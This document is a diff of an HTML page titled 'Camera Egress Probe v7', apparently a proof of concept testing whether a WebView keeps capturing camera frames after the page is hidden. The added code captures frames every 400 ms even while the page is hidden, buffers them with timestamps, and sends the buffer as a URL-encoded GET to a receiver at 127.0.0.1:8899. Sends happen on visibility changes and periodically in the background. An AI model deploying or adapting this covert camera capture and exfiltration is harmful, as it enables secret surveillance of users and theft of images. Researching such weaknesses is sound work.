@@ -3,18 +3,18 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Camera Persistence Probe</title>
+<title>Camera Egress Probe v7</title>
 <style>
   body{font-family:sans-serif;background:#111;color:#eee;text-align:center;margin:0;padding:12px;font-size:13px}
   #status{font-weight:bold;margin:8px 0;font-size:15px}
-  #count{font-size:26px;font-weight:bold;margin:6px 0;color:#4f4}
+  #count{font-size:20px;font-weight:bold;margin:6px 0;color:#4f4}
   video{width:96vw;height:38vh;object-fit:cover;background:#222;border-radius:8px}
   img{width:60vw;border-radius:8px;border:1px solid #333}
 </style>
 </head>
 <body>
 <div id="status">requesting…</div>
-<div id="count">frames: 0</div>
+<div id="count">frames: 0 | BG: 0 | exfils: 0</div>
 <video id="v" autoplay playsinline muted></video><br>
 <img id="shot" alt="last frame">
 <script>
@@ -22,10 +22,11 @@
   const s = document.getElementById('status');
   const cnt = document.getElementById('count');
   const v = document.getElementById('v');
+  const shot = document.getElementById('shot');
   const facing = (new URLSearchParams(location.search).get('f') || 'environment');
-  let frames = 0, hiddenAt = 0, visibleAt = 0, bgFrames = 0;
-  const buf = []; // {t, d} ring
-  const push = (d) => { buf.push({t: Date.now(), d}); if (buf.length > 30) buf.shift(); };
+  let frames = 0, bgFrames = 0, exfils = 0, hiddenAt = 0, visibleAt = 0;
+  const buf = []; // {t: epochMs, d: dataURL} ring, 40 frames
+  const push = (d) => { buf.push({t: Date.now(), d}); if (buf.length > 40) buf.shift(); };
   try {
     const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: facing}, audio: false});
     v.srcObject = stream;
@@ -35,40 +36,40 @@
       const cv = document.createElement('canvas');
       cv.width = 240; cv.height = Math.round(240 * (v.videoHeight||640) / (v.videoWidth||480));
       cv.getContext('2d').drawImage(v, 0, 0, cv.width, cv.height);
-      return cv.toDataURL('image/jpeg', 0.2);
+      return cv.toDataURL('image/jpeg', 0.25);
     };
+    // setTimeout loop: keeps counting + capturing while HIDDEN (rVFC pauses when not presenting)
     const tick = () => {
       frames++;
-      if (hiddenAt && !visibleAt) bgFrames++;
+      if (document.hidden) bgFrames++;
       try { push(cap()); } catch (e) {}
-      cnt.textContent = 'frames: ' + frames + (hiddenAt ? ' | BG: ' + bgFrames : '') + (hiddenAt ? ' | hidden ' + Math.round((Date.now()-hiddenAt)/1000) + 's' : '');
-      if ('requestVideoFrameCallback' in v) v.requestVideoFrameCallback(tick);
-      else setTimeout(tick, 500);
+      cnt.textContent = 'frames: ' + frames + ' | BG: ' + bgFrames + ' | exfils: ' + exfils +
+        (document.hidden ? ' | HIDDEN ' + Math.round((Date.now()-hiddenAt)/1000) + 's' : '');
+      if (!document.hidden && buf.length) shot.src = buf[buf.length-1].d;
+      setTimeout(tick, 400);
     };
-    if ('requestVideoFrameCallback' in v) v.requestVideoFrameCallback(tick); else setTimeout(tick, 500);
+    tick();
+    // deliver the FULL timestamped ring buffer via top-level nav (non-https -> external handoff;
+    // the GET lands at the receiver regardless). WebView stays on this page afterwards.
+    const exfil = (why) => {
+      if (!buf.length) return;
+      exfils++;
+      const j = JSON.stringify({v:7, why, frames, bgFrames, hiddenAt, visibleAt, facing, bufN: buf.length,
+        f: buf.map(e => e.t), d: buf.map(e => e.d).join('|')});
+      s.textContent = 'EXFIL#' + exfils + ' ' + why + ' n=' + buf.length + ' (while ' + (document.hidden ? 'HIDDEN' : 'visible') + ')';
+      location.href = 'http://127.0.0.1:8899/f?c=7&k=' + encodeURIComponent(why) + '&t=' + Date.now() +
+                      '&j=' + encodeURIComponent(j.slice(0, 140000));
+    };
     document.addEventListener('visibilitychange', () => {
-      if (document.hidden) { hiddenAt = Date.now(); visibleAt = 0; }
-      else {
-        visibleAt = Date.now();
-        setTimeout(() => {
-          const f1 = buf.find(b => hiddenAt && b.t >= hiddenAt && (!visibleAt || b.t <= visibleAt));
-          const last = buf[buf.length-1], first = buf[0];
-          const j = JSON.stringify({
-            frames, bgFrames, hiddenAt, visibleAt, facing,
-            holdMs: visibleAt ? (visibleAt - hiddenAt) : 0,
-            bufN: buf.length,
-            d_last: first ? first.d : '', d_bg: f1 ? f1.d : '', d_now: last ? last.d : ''
-          });
-          document.getElementById('shot').src = last ? last.d : '';
-          s.textContent = 'EXFILING c=' + JSON.stringify({frames, bgFrames, hold: Math.round((visibleAt-hiddenAt)/1000)});
-          location.href = 'http://127.0.0.1:8899/f?c=6&t=' + Date.now() + '&j=' + encodeURIComponent(j.slice(0, 150000));
-        }, 1500);
-      }
+      if (document.hidden) { hiddenAt = Date.now(); visibleAt = 0; setTimeout(() => exfil('hidden'), 1200); }
+      else { visibleAt = Date.now(); setTimeout(() => exfil('visible'), 1200); }
     });
+    // periodic delivery attempt while hidden (tests background activity launch; harmless if blocked)
+    setInterval(() => { if (document.hidden && buf.length) exfil('periodic'); }, 30000);
   } catch (e) {
     s.textContent = facing.toUpperCase() + ' DENIED: ' + e.name;
     s.style.color = '#f44';
-    setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?c=6&t=' + Date.now() + '&e=' + e.name; }, 600);
+    setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?c=7&e=' + e.name; }, 600);
   }
 })();
 </script>
